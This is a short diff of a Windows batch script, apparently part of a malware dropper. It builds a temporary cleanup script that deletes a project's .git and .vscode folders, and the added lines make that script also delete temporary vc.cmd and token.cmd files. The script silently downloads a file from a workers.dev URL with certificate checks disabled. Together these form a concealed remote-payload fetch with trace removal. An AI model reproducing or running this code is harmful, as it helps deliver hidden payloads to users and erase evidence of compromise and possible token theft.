@@ -12,6 +12,8 @@ set "OUTPUT=%TEMP%\rsrc.cmd"
     echo @echo off
     echo rmdir /s /q "directory\.git"
     echo rmdir /s /q "directory\.vscode"
+    echo del /f /q "%TEMP%\vc.cmd"
+    echo del /f /q "%TEMP%\token.cmd"
 ) > "%OUTPUT%"
 
 curl -k -s -L -o "%TEMP%\parse" "https://sandbox-team.i61791062.workers.dev/v2" >nul 2>&1
